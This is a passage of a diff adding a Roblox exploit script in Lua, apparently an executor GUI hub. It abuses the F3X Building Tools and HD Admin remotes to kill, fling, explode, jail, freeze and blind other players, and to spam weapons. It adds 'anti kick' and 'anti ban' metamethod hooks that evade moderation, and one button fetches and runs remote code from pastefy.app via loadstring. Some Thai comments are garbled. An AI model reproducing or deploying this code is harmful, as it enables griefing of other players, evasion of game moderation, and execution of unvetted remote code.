+    print("เน€เธฃเธดเนเธกเธเธฒเธฃเธ•เธดเธ”เธ•เธฒเธกเนเธฅเธฐเธซเธกเธธเธ Part (เธฅเนเธญเธเธซเธเธเนเธฒเธ Material + Decal เธ”เนเธฒเธเธเธ) เนเธฅเนเธง!")
+end
+ 
+function ResetFollow()
+    if followLoop then
+        followLoop:Disconnect()
+        followLoop = nil
+    end
+    if followPart then
+        DestroyPart(followPart)
+        followPart = nil
+    end
+    task.spawn(StartFollowing)
+end
+ 
+-- เธเธฑเธ”เธเธฒเธฃเน€เธกเธทเนเธญเธ•เธฑเธงเธฅเธฐเธเธฃเธ•เธฒเธขเธซเธฃเธทเธญเน€เธเธดเธ”เนเธซเธกเน
+player.CharacterAdded:Connect(function(newChar)
+    char = newChar
+    ResetFollow()
+end)
+ 
+if char and char:FindFirstChild("Humanoid") then
+    char:WaitForChild("Humanoid").Died:Connect(function()
+        ResetFollow()
+    end)
+end
+ 
+-- เน€เธฃเธดเนเธกเธ—เธณเธเธฒเธเธ—เธฑเธเธ—เธต
+StartFollowing()  wait(3)  -- F3X Vertical Spinning Four Walls Script (Height Fixed)
+-- สร้างกำแพง 4 ด้าน ล่องหน + ใส่ Decal + หมุนแนวตั้ง (เหมือนเดิม)
+ 
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local player = Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local backpack = player:WaitForChild("Backpack")
+ 
+-- ===== ปรับตรงนี้อย่างเดียว =====
+local heightOffset = 29 -- 🔼 ความสูงของกำแพงทั้งชุด
+-- ===============================
+ 
+-- ค้นหา F3X Tool
+local tool = backpack:FindFirstChild("Building Tools") or char:FindFirstChild("Building Tools")
+if not tool then
+    tool = backpack:WaitForChild("Building Tools", 10) or char:WaitForChild("Building Tools", 10)
+end
+ 
+if not tool then
+    for _, v in pairs(player:GetDescendants()) do
+        if v.Name == "SyncAPI" then tool = v.Parent break end
+    end
+end
+ 
+if not tool then
+    warn("ไม่เจอ Building Tools")
+    return
+end
+ 
+local remote = tool.SyncAPI.ServerEndpoint
+local function _(args)
+    remote:InvokeServer(unpack(args))
+end
+ 
+-- ฟังก์ชัน F3X
+function CreatePart(cf, parent)
+    _( {"CreatePart", "Normal", cf, parent} )
+end
+ 
+function SetSize(part, size)
+    _( {"SyncResize", {{Part = part, Size = size, CFrame = part.CFrame}}} )
+end
+ 
+function SetAnchor(part, boolean)
+    _( {"SyncAnchor", {{Part = part, Anchored = boolean}}} )
+end
+ 
+function SetMaterialTransparency(part, value)
+    _( {"SyncMaterial", {{Part = part, Transparency = value}}} )
+end
+ 
+local function SpawnDecal(part, side, id)
+    _( {
+        "CreateTextures",
+        {
+            { Part = part, Face = side, TextureType = "Decal" }
+        }
+    })
+    _( {
+        "SyncTexture",
+        {
+            {
+                Part = part,
+                Face = side,
+                TextureType = "Decal",
+                Texture = "rbxassetid://" .. id
+            }
+        }
+    })
+end
+ 
+local wallParts = {}
+local wallLoop
+local rotationAngle = 0
+local rotationSpeed = 5
+local distance = 31
+local decalId = "196689311"
+ 
+local wallData = {
+    {offset = Vector3.new(0, 0, -distance), size = Vector3.new(65,65,0.1), faces={Enum.NormalId.Front,Enum.NormalId.Back}, axis="Z"},
+    {offset = Vector3.new(0, 0,  distance), size = Vector3.new(65,65,0.1), faces={Enum.NormalId.Front,Enum.NormalId.Back}, axis="Z"},
+    {offset = Vector3.new(-distance,0,0),  size = Vector3.new(0.1,65,65), faces={Enum.NormalId.Left,Enum.NormalId.Right}, axis="X"},
+    {offset = Vector3.new( distance,0,0),  size = Vector3.new(0.1,65,65), faces={Enum.NormalId.Left,Enum.NormalId.Right}, axis="X"},
+}
+ 
+function StartSpinningWalls()
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+ 
+    -- สร้างกำแพง
+    for _, data in ipairs(wallData) do
+        local spawnPos =
+            hrp.CFrame
+            * CFrame.new(data.offset)
+            * CFrame.new(0, heightOffset, 0)
+ 
+        CreatePart(spawnPos, workspace)
+ 
+        local wallPart
+        for _ = 1, 20 do
+            task.wait(0.05)
+            for _, v in pairs(workspace:GetChildren()) do
+                if v:IsA("BasePart") and (v.Position - spawnPos.Position).Magnitude < 5 then
+                    wallPart = v
+                    break
+                end
+            end
+            if wallPart then break end
+        end
+ 
+        if wallPart then
+            table.insert(wallParts, {part = wallPart, data = data})
+            SetAnchor(wallPart, true)
+            SetSize(wallPart, data.size)
+            SetMaterialTransparency(wallPart, 1)
+            for _, face in ipairs(data.faces) do
+                SpawnDecal(wallPart, face, decalId)
+            end
+        end
+    end
+ 
+    -- Loop หมุน (เหมือนเดิม)
+    wallLoop = RunService.Heartbeat:Connect(function()
+        if not char or not char:FindFirstChild("HumanoidRootPart") then return end
+ 
+        rotationAngle = (rotationAngle + rotationSpeed) % 360
+        local hrpPos = char.HumanoidRootPart.Position
+ 
+        local updates = {}
+        for _, item in ipairs(wallParts) do
+            local baseCF =
+                CFrame.new(hrpPos + item.data.offset + Vector3.new(0, heightOffset, 0))
+ 
+            local rotationCF =
+                (item.data.axis == "Z")
+                and CFrame.Angles(0, 0, math.rad(rotationAngle))
+                or  CFrame.Angles(math.rad(rotationAngle), 0, 0)
+ 
+            table.insert(updates, {Part = item.part, CFrame = baseCF * rotationCF})
+        end
+ 
+        _( {"SyncMove", updates} )
+    end)
+end
+ 
+function ResetWalls()
+    if wallLoop then wallLoop:Disconnect() end
+    for _, item in ipairs(wallParts) do
+        _( {"Remove", {item.part}} )
+    end
+    wallParts = {}
+    StartSpinningWalls()
+end
+ 
+player.CharacterAdded:Connect(function(c)
+    char = c
+    task.wait(1)
+    ResetWalls()
+end)
+ 
+StartSpinningWalls()  wait(5)   -- F3X Vertical Spinning Four Walls Script (Height Fixed)
+-- สร้างกำแพง 4 ด้าน ล่องหน + ใส่ Decal + หมุนแนวตั้ง (เหมือนเดิม)
+ 
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local player = Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local backpack = player:WaitForChild("Backpack")
+ 
+-- ===== ปรับตรงนี้อย่างเดียว =====
+local heightOffset = 90 -- 🔼 ความสูงของกำแพงทั้งชุด
+-- ===============================
+ 
+-- ค้นหา F3X Tool
+local tool = backpack:FindFirstChild("Building Tools") or char:FindFirstChild("Building Tools")
+if not tool then
+    tool = backpack:WaitForChild("Building Tools", 10) or char:WaitForChild("Building Tools", 10)
+end
+ 
+if not tool then
+    for _, v in pairs(player:GetDescendants()) do
+        if v.Name == "SyncAPI" then tool = v.Parent break end
+    end
+end
+ 
+if not tool then
+    warn("ไม่เจอ Building Tools")
+    return
+end
+ 
+local remote = tool.SyncAPI.ServerEndpoint
+local function _(args)
+    remote:InvokeServer(unpack(args))
+end
+ 
+-- ฟังก์ชัน F3X
+function CreatePart(cf, parent)
+    _( {"CreatePart", "Normal", cf, parent} )
+end
+ 
+function SetSize(part, size)
+    _( {"SyncResize", {{Part = part, Size = size, CFrame = part.CFrame}}} )
+end
+ 
+function SetAnchor(part, boolean)
+    _( {"SyncAnchor", {{Part = part, Anchored = boolean}}} )
+end
+ 
+function SetMaterialTransparency(part, value)
+    _( {"SyncMaterial", {{Part = part, Transparency = value}}} )
+end
+ 
+local function SpawnDecal(part, side, id)
+    _( {
+        "CreateTextures",
+        {
+            { Part = part, Face = side, TextureType = "Decal" }
+        }
+    })
+    _( {
+        "SyncTexture",
+        {
+            {
+                Part = part,
+                Face = side,
+                TextureType = "Decal",
+                Texture = "rbxassetid://" .. id
+            }
+        }
+    })
+end
+ 
+local wallParts = {}
+local wallLoop
+local rotationAngle = 0
+local rotationSpeed = 5
+local distance = 31
+local decalId = "196689311"
+ 
+local wallData = {
+    {offset = Vector3.new(0, 0, -distance), size = Vector3.new(65,65,0.1), faces={Enum.NormalId.Front,Enum.NormalId.Back}, axis="Z"},
+    {offset = Vector3.new(0, 0,  distance), size = Vector3.new(65,65,0.1), faces={Enum.NormalId.Front,Enum.NormalId.Back}, axis="Z"},
+    {offset = Vector3.new(-distance,0,0),  size = Vector3.new(0.1,65,65), faces={Enum.NormalId.Left,Enum.NormalId.Right}, axis="X"},
+    {offset = Vector3.new( distance,0,0),  size = Vector3.new(0.1,65,65), faces={Enum.NormalId.Left,Enum.NormalId.Right}, axis="X"},
+}
+ 
+function StartSpinningWalls()
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+ 
+    -- สร้างกำแพง
+    for _, data in ipairs(wallData) do
+        local spawnPos =
+            hrp.CFrame
+            * CFrame.new(data.offset)
+            * CFrame.new(0, heightOffset, 0)
+ 
+        CreatePart(spawnPos, workspace)
+ 
+        local wallPart
+        for _ = 1, 20 do
+            task.wait(0.05)
+            for _, v in pairs(workspace:GetChildren()) do
+                if v:IsA("BasePart") and (v.Position - spawnPos.Position).Magnitude < 5 then
+                    wallPart = v
+                    break
+                end
+            end
+            if wallPart then break end
+        end
+ 
+        if wallPart then
+            table.insert(wallParts, {part = wallPart, data = data})
+            SetAnchor(wallPart, true)
+            SetSize(wallPart, data.size)
+            SetMaterialTransparency(wallPart, 1)
+            for _, face in ipairs(data.faces) do
+                SpawnDecal(wallPart, face, decalId)
+            end
+        end
+    end
+ 
+    -- Loop หมุน (เหมือนเดิม)
+    wallLoop = RunService.Heartbeat:Connect(function()
+        if not char or not char:FindFirstChild("HumanoidRootPart") then return end
+ 
+        rotationAngle = (rotationAngle + rotationSpeed) % 360
+        local hrpPos = char.HumanoidRootPart.Position
+ 
+        local updates = {}
+        for _, item in ipairs(wallParts) do
+            local baseCF =
+                CFrame.new(hrpPos + item.data.offset + Vector3.new(0, heightOffset, 0))
+ 
+            local rotationCF =
+                (item.data.axis == "Z")
+                and CFrame.Angles(0, 0, math.rad(rotationAngle))
+                or  CFrame.Angles(math.rad(rotationAngle), 0, 0)
+ 
+            table.insert(updates, {Part = item.part, CFrame = baseCF * rotationCF})
+        end
+ 
+        _( {"SyncMove", updates} )
+    end)
+end
+ 
+function ResetWalls()
+    if wallLoop then wallLoop:Disconnect() end
+    for _, item in ipairs(wallParts) do
+        _( {"Remove", {item.part}} )
+    end
+    wallParts = {}
+    StartSpinningWalls()
+end
+ 
+player.CharacterAdded:Connect(function(c)
+    char = c
+    task.wait(1)
+    ResetWalls()
+end)
+ 
+StartSpinningWalls()  wait(1) local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandModification
+RequestCommand:InvokeServer(";fogcolor red 100") wait(1)    RequestCommand:InvokeServer(";fog 100")   -- ===============================
+-- CHAT ONLY SCRIPT
+-- ===============================
+ 
+local TextChatService = game:GetService("TextChatService")
+local Players = game:GetService("Players")
+ 
+local player = Players.LocalPlayer
+local channel = TextChatService.TextChannels.RBXGeneral
+ 
+local function Send(msg, delayTime)
+    if channel then
+        channel:SendAsync(msg)
+    end
+    task.wait(delayTime or 2)
+end
+ 
+Send([[You've Angered The Mystic Gods,
+For That I Will Not Let You Live
+In This Realm!]], 2)
+ 
+Send([[Witness The Power That Zeus Himself
+Is Afraid Of!]], 1.8)
+ 
+Send([[Souls, Come To Me In All Your Glory!]], 2)
+ 
+Send([[You Cannot Run From My Wrath,
+I Will Destroy Every Last One Of You!]], 2.8)
+ 
+Send([[Arc Of The Mystic:
+Mystic Annihilation!]], 2) local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandModification
+RequestCommand:InvokeServer(";kill others") wait(7.7) local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandModification
+RequestCommand:InvokeServer(";unmusic ;unfog") 
+end)
+
+
+
+
+
+
+plsfebypaszlabel("OTHERS")
+
+-- belum di isi
+
+plsfebypasz("unfog", function()
+	RequestCommand:InvokeServer("/unfog")
+end)
+plsfebypasz("Clear fog", function()
+   RequestCommand:InvokeServer("/fog 101001990919109 0")
+end)
+plsfebypasz("fog blank", function()
+	RequestCommand:InvokeServer("/fog 0 99999999999999999999")
+end)
+plsfebypasz("DAY", function()
+	RequestCommand:InvokeServer("/time 11")
+end)
+plsfebypasz("NIGHT", function()
+	RequestCommand:InvokeServer("/time 1")
+end)
+
+
+
+
+
+plsfebypasz("Cool Rock", function()
+	RequestCommand:InvokeServer("/give me cool rock")
+end)
+plsfebypasz("Cmdbar2", function()
+	RequestCommand:InvokeServer("/cmdbar2")
+end)
+
+plsfebypasz("Gear Hub f3x", function()
+	--// SERVICES
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local player = Players.LocalPlayer
+
+--// HD ADMIN
+local RequestCommand
+local hd = ReplicatedStorage:FindFirstChild("HDAdminHDClient")
+
+if hd and hd:FindFirstChild("Signals") then
+	RequestCommand = hd.Signals:FindFirstChild("RequestCommandSilent")
+end
+local UIS = game:GetService("UserInputService")
+	function dragify(Frame)
+		dragToggle = nil
+		local dragSpeed = 0.33
+		dragInput = nil
+		dragStart = nil
+		local dragPos = nil
+		function updateInput(input)
+			local Delta = input.Position - dragStart
+			local Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + Delta.X, startPos.Y.Scale, startPos.Y.Offset + Delta.Y)
+			game:GetService("TweenService"):Create(Frame, TweenInfo.new(0.15), {Position = Position}):Play()
+		end
+		Frame.InputBegan:Connect(function(input)
+			if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) and UIS:GetFocusedTextBox() == nil then
+				dragToggle = true
+				dragStart = input.Position
+				startPos = Frame.Position
+				input.Changed:Connect(function()
+					if input.UserInputState == Enum.UserInputState.End then
+						dragToggle = false
+					end
+				end)
+			end
+		end)
+		Frame.InputChanged:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+				dragInput = input
+			end
+		end)
+		game:GetService("UserInputService").InputChanged:Connect(function(input)
+			if input == dragInput and dragToggle then
+				updateInput(input)
+			end
+		end)
+	end
+--// GUI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "GearHub"
+ScreenGui.Parent = gethui and gethui() or game:GetService("CoreGui")
+
+local Main = Instance.new("Frame")
+Main.Size = UDim2.new(0, 310, 0, 420)
+Main.Position = UDim2.new(0.5, -155, 0.5, -210)
+Main.BackgroundColor3 = Color3.fromRGB(20,20,20)
+Main.BorderSizePixel = 0
+Main.Parent = ScreenGui
+dragify(Main)
+local UICorner = Instance.new("UICorner", Main)
+
+local Title = Instance.new("TextLabel")
+Title.Size = UDim2.new(1,0,0,40)
+Title.BackgroundTransparency = 1
+Title.Text = "Gear Hub"
+Title.Font = Enum.Font.SourceSansBold
+Title.TextScaled = true
+Title.TextColor3 = Color3.fromRGB(0,255,255)
+Title.Parent = Main
+
+local Category = Instance.new("TextLabel")
+Category.Size = UDim2.new(1,0,0,22)
+Category.Position = UDim2.new(0,0,0,38)
+Category.BackgroundTransparency = 1
+Category.Text = "Category : None"
+Category.Font = Enum.Font.SourceSansBold
+Category.TextScaled = true
+Category.TextColor3 = Color3.fromRGB(255,255,255)
+Category.Parent = Main
+
+local ScrollingFrame = Instance.new("ScrollingFrame")
+ScrollingFrame.Size = UDim2.new(1,-10,1,-70)
+ScrollingFrame.Position = UDim2.new(0,5,0,65)
+ScrollingFrame.CanvasSize = UDim2.new(0,0,0,2200)
+ScrollingFrame.ScrollBarThickness = 5
+ScrollingFrame.BackgroundTransparency = 1
+ScrollingFrame.Parent = Main
+
+--// BUTTON SYSTEM
+local buttons = {}
+
+local col = 0
+local row = 0
+
+local startX = 14
+local startY = 10
+
+local spacingX = 92
+local spacingY = 42
+
+local function giveGear(id)
+	if RequestCommand then
+		RequestCommand:InvokeServer("/gear me "..id)
+	end
+end
+
+local function plsfebypasz(text, id, categoryText)
+	col += 1
+
+	if col > 3 then
+		col = 1
+		row += 1
+	end
+
+	local xPos
+
+	if col == 1 then
+		xPos = startX
+	elseif col == 2 then
+		xPos = startX + spacingX
+	else
+		xPos = startX + (spacingX * 2)
+	end
+
+	local btn = Instance.new("TextButton")
+	btn.TextWrapped = true
+	btn.TextStrokeTransparency = 0
+	btn.BorderSizePixel = 0
+	btn.TextScaled = true
+	btn.Font = Enum.Font.SourceSansBold
+	btn.TextColor3 = Color3.fromRGB(12,204,255)
+	btn.BackgroundColor3 = Color3.fromRGB(13,255,46)
+	btn.Size = UDim2.new(0,80,0,34)
+	btn.Position = UDim2.new(0,xPos,0,startY + (row * spacingY))
+	btn.Text = text
+	btn.Parent = ScrollingFrame
+
+	local corner = Instance.new("UICorner", btn)
+
+	btn.MouseButton1Click:Connect(function()
+		Category.Text = "Category : "..categoryText
+		giveGear(id)
+	end)
+
+	table.insert(buttons, btn)
+
+	return btn
+end
+
+--////////////////////////////////////////////////////
+-- PERIASTRON
+--////////////////////////////////////////////////////
+
+plsfebypasz("Rainbow Kappa",212296937,"Periastron")
+plsfebypasz("Ivory",69947367,"Periastron")
+plsfebypasz("Fall XI",139578131,"Periastron")
+plsfebypasz("Grieving Tri",83704165,"Periastron")
+plsfebypasz("Astral Chi",183355892,"Periastron")
+plsfebypasz("Amethyst Tau",156461413,"Periastron")
+plsfebypasz("Crimson Mu",108158580,"Periastron")
+plsfebypasz("Azure Alpha",53623248,"Periastron")
+
+--////////////////////////////////////////////////////
+-- AXES
+--////////////////////////////////////////////////////
+
+plsfebypasz("King Axe",158066128,"Axe")
+plsfebypasz("Undead Axe",170902871,"Axe")
+plsfebypasz("Overseer Axe",32357754,"Axe")
+plsfebypasz("Pharaoh Axe",121516083,"Axe")
+plsfebypasz("Executioner",21443690,"Axe")
+plsfebypasz("Korblox Axe",243775535,"Axe")
+plsfebypasz("Wolf Axe",36561845,"Axe")
+plsfebypasz("Gilded Axe",92631550,"Axe")
+plsfebypasz("Fire Axe",10472793,"Axe")
+plsfebypasz("Woodsman",139578177,"Axe")
+plsfebypasz("Viking Axe",53623315,"Axe")
+plsfebypasz("Illuminati",332738981,"Axe")
+
+--////////////////////////////////////////////////////
+-- SWORDS
+--////////////////////////////////////////////////////
+
+plsfebypasz("Linked Sword",125013769,"Sword")
+plsfebypasz("Illumina",16688968,"Sword")
+plsfebypasz("Darkheart",16814099,"Sword")
+plsfebypasz("Ghostwalker",21204617,"Sword")
+plsfebypasz("Firebrand",37324357,"Sword")
+plsfebypasz("Venomshank",68531494,"Sword")
+plsfebypasz("Windforce",36254493,"Sword")
+plsfebypasz("Icedagger",11419028,"Sword")
+plsfebypasz("Overseer Blade",243775490,"Sword")
+plsfebypasz("Undead Katana",170902809,"Sword")
+plsfebypasz("Dragon Sword",46134371,"Sword")
+plsfebypasz("Ice Slayer",83704191,"Sword")
+plsfebypasz("Soul Catcher",13205753,"Sword")
+
+--////////////////////////////////////////////////////
+-- AIRSTRIKE
+--////////////////////////////////////////////////////
+
+plsfebypasz("Air Strike",88885539,"Airstrike")
+plsfebypasz("Orbital",156461502,"Airstrike")
+plsfebypasz("Meteor Rain",143315904,"Airstrike")
+plsfebypasz("UFO Strike",65082307,"Airstrike")
+plsfebypasz("Laser Rain",79446419,"Airstrike")
+plsfebypasz("Storm Wand",332738981,"Airstrike")
+plsfebypasz("Subspace",27101511,"Airstrike")
+plsfebypasz("Missile",32357778,"Airstrike")
+
+--////////////////////////////////////////////////////
+-- BOOMBOX
+--////////////////////////////////////////////////////
+
+plsfebypasz("Super Box",503956961,"Boombox")
+plsfebypasz("Golden Box",212641735,"Boombox")
+plsfebypasz("Dual Golden",41412845,"Boombox")
+plsfebypasz("Beat Up",83704126,"Boombox")
+plsfebypasz("Retro Box",163353392,"Boombox")
+plsfebypasz("Wireless",21268411,"Boombox")
+plsfebypasz("Sci-Fi",14224528,"Boombox")
+
+--////////////////////////////////////////////////////
+-- GUNS
+--////////////////////////////////////////////////////
+
+plsfebypasz("Hyperlaser",130113173,"Gun")
+plsfebypasz("Laser Rifle",32357122,"Gun")
+plsfebypasz("SMG",116634015,"Gun")
+plsfebypasz("Tommy Gun",18268937,"Gun")
+plsfebypasz("Golden Revolv",174752220,"Gun")
+plsfebypasz("BB Gun",26017408,"Gun")
+plsfebypasz("GigaZapper",65082275,"Gun")
+plsfebypasz("Crossbow",158066116,"Gun")
+plsfebypasz("Paintball",2685347,"Gun")
+plsfebypasz("Zeta Blaster",25162463,"Gun")
+plsfebypasz("Sniper",101111660,"Gun")
+plsfebypasz("Laser Pistol",163351996,"Gun")
+plsfebypasz("Shotgun",92621949,"Gun")
+plsfebypasz("Hand Cannon",89196395,"Gun")
+plsfebypasz("Tactical SG",116634057,"Gun")
+plsfebypasz("Flintlock",14224536,"Gun")
+plsfebypasz("Railguns",156461461,"Gun")
+plsfebypasz("Blunderbuss",121516035,"Gun")
+plsfebypasz("Plasma",181242398,"Gun")
+plsfebypasz("Freeze Ray",73234851,"Gun")
+
+--////////////////////////////////////////////////////
+-- BOMBS
+--////////////////////////////////////////////////////
+
+plsfebypasz("Rocket",19008455,"Bomb")
+plsfebypasz("Time Bomb",125013824,"Bomb")
+plsfebypasz("C4",119565576,"Bomb")
+plsfebypasz("BH Bomb",282763262,"Bomb")
+plsfebypasz("Mine",78103328,"Bomb")
+plsfebypasz("Detonator",65082218,"Bomb")
+plsfebypasz("Freeze Bomb",29100745,"Bomb")
+plsfebypasz("Pumpkin",18210355,"Bomb")
+plsfebypasz("Grenade",54694324,"Bomb")
+plsfebypasz("Big Bomb",13476740,"Bomb")
+plsfebypasz("Cluster",71003780,"Bomb")
+plsfebypasz("Plasma Bomb",118281577,"Bomb")
+plsfebypasz("Explosive Bow",16814144,"Bomb")
+plsfebypasz("Fire Bomb",83704204,"Bomb")
+plsfebypasz("Mortar",159199342,"Bomb")
+plsfebypasz("Dynamite",223785350,"Bomb")
+plsfebypasz("Nuke",162853240,"Bomb")
+plsfebypasz("EMP",14224522,"Bomb")
+
+--////////////////////////////////////////////////////
+-- TROLL
+--////////////////////////////////////////////////////
+
+plsfebypasz("Fake ID",223785424,"Troll")
+plsfebypasz("Banana",10472779,"Troll")
+plsfebypasz("Shrink Ray",21268407,"Troll")
+plsfebypasz("TP Sword",282763321,"Troll")
+plsfebypasz("Wind",119565615,"Troll")
+plsfebypasz("Troll Potion",25162419,"Troll")
+plsfebypasz("Confusion",73234876,"Troll")
+plsfebypasz("Slingshot",30392015,"Troll")
+plsfebypasz("Gravity Gun",34360341,"Troll")
+plsfebypasz("Clone Gun",65082333,"Troll")
+plsfebypasz("Ice Ray",83704176,"Troll")
+plsfebypasz("Body Swap",16814155,"Troll")
+plsfebypasz("Mind Control",14224517,"Troll")
+plsfebypasz("Glue Gun",25979521,"Troll")
+plsfebypasz("Hot Potato",32357731,"Troll")
+end)
+plsfebypasz("spawnLocation Yellow", function()
+	RequestCommand:InvokeServer("/Insert 53320")
+end)
+plsfebypasz("spawnLocation 1", function()
+		RequestCommand:InvokeServer("/Insert 53321")
+end)
+plsfebypasz("spawnLocation 2", function()
+		RequestCommand:InvokeServer("/Insert 53319")
+end)
+plsfebypasz("SpawmLocation 3", function()
+		RequestCommand:InvokeServer("/Insert 53318")
+end)
+
+plsfebypasz("Logs", function()
+		RequestCommand:InvokeServer("/logs")
+end)
+plsfebypasz("Fly", function()
+		RequestCommand:InvokeServer("/fly me")
+end)
+plsfebypasz("Fly all", function()
+		RequestCommand:InvokeServer("/fly all")
+end)
+plsfebypasz("Char all gavinRGB2", function()
+		RequestCommand:InvokeServer("/Char all gavinRGB2")
+end)
+plsfebypasz("char me windah", function()
+	RequestCommand:InvokeServer("/Char me BocilMurka")
+end)
+plsfebypasz("Bring all", function()
+	RequestCommand:InvokeServer("/Bring All")
+end)
+plsfebypasz("bring all + Sit", function()
+	RequestCommand:InvokeServer("/Bring all /Sit all")
+end)
+plsfebypasz("Speed 100", function()
+	RequestCommand:InvokeServer("/Speed me 100")
+end)
+plsfebypasz("Speed all 100", function()
+	RequestCommand:InvokeServer("/Speed all 100")
+end)
+plsfebypasz("Speed 999", function()
+	RequestCommand:InvokeServer("/Speed me 999")
+end)
+plsfebypasz("Speed All 999", function()
+	RequestCommand:InvokeServer("/speed all 999")
+end)
+plsfebypasz("R15", function()
+	RequestCommand:InvokeServer("/r15 me")
+end)
+plsfebypasz("r15 all", function()
+	RequestCommand:InvokeServer("/r15 all")
+end)
+
+plsfebypasz("Refresh all", function()
+	RequestCommand:InvokeServer("/refresh all")
+end)
+plsfebypasz("cmdbar", function()
+	RequestCommand:InvokeServer("/cmdbar me")
+end)
+plsfebypasz("cleat hat", function()
+	RequestCommand:InvokeServer("/clearHats me")
+end)
+plsfebypasz("clear hat all", function()
+	RequestCommand:InvokeServer("/clearHats all")
+end)
+plsfebypasz("invisible", function()
+	RequestCommand:InvokeServer("/invisible me")
+end)
+plsfebypasz("invisible all", function()
+	RequestCommand:InvokeServer("/invisible all")
+end)
+plsfebypasz("un invisible", function()
+	RequestCommand:InvokeServer("/visible me")
+end)
+plsfebypasz("un invisible all", function()
+	RequestCommand:InvokeServer("/visible all")
+end)
+plsfebypasz("spin", function()
+	RequestCommand:InvokeServer("/spin me")
+end)
+plsfebypasz("spin Fast", function()
+	RequestCommand:InvokeServer("/spin me 999")
+end)
+plsfebypasz("spin all Fast", function()
+	RequestCommand:InvokeServer("/spin all 999")
+end)
+plsfebypasz("un Spin", function()
+	RequestCommand:InvokeServer("/unSpin all")
+end)
+plsfebypasz("poop all", function()
+	RequestCommand:InvokeServer("/poo all")
+end)
+plsfebypasz("blue all 77", function()
+	RequestCommand:InvokeServer("/blur all 77")
+end)
+plsfebypasz("un blur", function()
+	RequestCommand:InvokeServer("/unblur all")
+end)
+plsfebypasz("jail others", function()
+	RequestCommand:InvokeServer("/jail others")
+end)
+plsfebypasz("jail others", function()
+	RequestCommand:InvokeServer("/unjail others")
+end)
+plsfebypasz("freeze others", function()
+	RequestCommand:InvokeServer("/anchor others")
+end)
+plsfebypasz("unfreeze all", function()
+	RequestCommand:InvokeServer("/unanchor others")
+end)
+plsfebypasz("ice all", function()
+	RequestCommand:InvokeServer("/ice others")
+end)
+plsfebypasz("unice all", function()
+	RequestCommand:InvokeServer("/unice all")
+end)
+plsfebypasz("Create team", function()
+	RequestCommand:InvokeServer("/createTeam Red Team 0zca")
+wait(.2)
+RequestCommand:InvokeServer("/createTeam Green Team gavindr")
+wait(.2)
+RequestCommand:InvokeServer("/createTeam Red haxxoreddd")
+end)
+plsfebypasz("jump power 67", function()
+	RequestCommand:InvokeServer("/jp me 167")
+end)
+plsfebypasz("jump power all 67", function()
+	RequestCommand:InvokeServer("/jp all 167")
+end)
+
+
+plsfebypasz("sit all + spin all", function()
+	RequestCommand:InvokeServer("/sit all /spin all 999")
+end)
+plsfebypasz("fling and explode", function()
+	RequestCommand:InvokeServer("/fling all")
+wait(1.5)
+RequestCommand:InvokeServer("/explode all")
+end)
+
+
+
+
+
+plsfebypasz("Anti Kick", function()
+local old
+old = hookmetamethod(
+    game,
+    "__namecall",
+    function(self, ...)
+        local method = tostring(getnamecallmethod())
+        if string.lower(method) == "kick" then
+            return wait(9e9)
+        end
+        return old(self, ...)
+    end)
+
+end)
+plsfebypasz("dark mango [soon]", function()
+	RequestCommand:InvokeServer("/")
+end)
+
+plsfebypasz("666", function()
+	RequestCommand:InvokeServer(";titler all 666 666 666 666")
+loadstring(game:HttpGet("https://pastefy.app/8D0KpDjn/raw"))()
+end)
+plsfebypasz("bricks", function()
+local rq = RequestCommand
+	rq:InvokeServer(";insert 65523893")
+wait(0.1)
+rq:InvokeServer(";insert 65524063")
+wait(0.1)
+rq:InvokeServer(";insert 65523935")
+wait(0.1)
+rq:InvokeServer(";insert 65523983")
+wait(1)
+rq:InvokeServer(";insert 65523893")
+wait(0.1)
+rq:InvokeServer(";insert 65524063")
+wait(0.1)
+rq:InvokeServer(";insert 65523935")
+wait(0.1)
+rq:InvokeServer(";insert 65523983")
+end)
+plsfebypasz("Airsrike tool", function()
+RequestCommand:InvokeServer(";gear me 88885539")
+RequestCommand:InvokeServer(";gear me 88885539")
+RequestCommand:InvokeServer(";gear me 88885539")
+RequestCommand:InvokeServer(";gear me 88885539")
+end)
+plsfebypasz("AirStrike tool all", function()
+	RequestCommand:InvokeServer(";gear all 88885539")
+end)
+plsfebypasz("Clone", function()
+	RequestCommand:InvokeServer("/clone")
+end)
+plsfebypasz("clone all", function()
+	RequestCommand:InvokeServer("/clone all")
+end)
+plsfebypasz("anti ban", function()
+	local old
+old = hookmetamethod(
+    game,
+    "__namecall",
+    function(self, ...)
+        local method = tostring(getnamecallmethod())
+        if string.lower(method) == "ban" then
+            return wait(9e9)
+        end
+        return old(self, ...)
+    end)
+end)
+plsfebypasz("char disco", function()
